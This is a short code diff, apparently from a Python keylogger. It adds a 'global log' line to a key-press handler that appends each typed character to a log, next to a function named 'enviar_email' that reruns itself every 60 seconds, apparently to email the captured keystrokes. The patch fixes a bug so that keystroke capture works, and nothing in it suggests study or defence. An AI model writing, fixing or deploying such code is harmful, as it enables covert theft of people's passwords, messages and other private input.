@@ -33,6 +33,7 @@ def enviar_email():
     Timer(60, enviar_email).start()
 
     def on_press(key):
+        global log
         try:
             log += key.char
         except AttributeError:
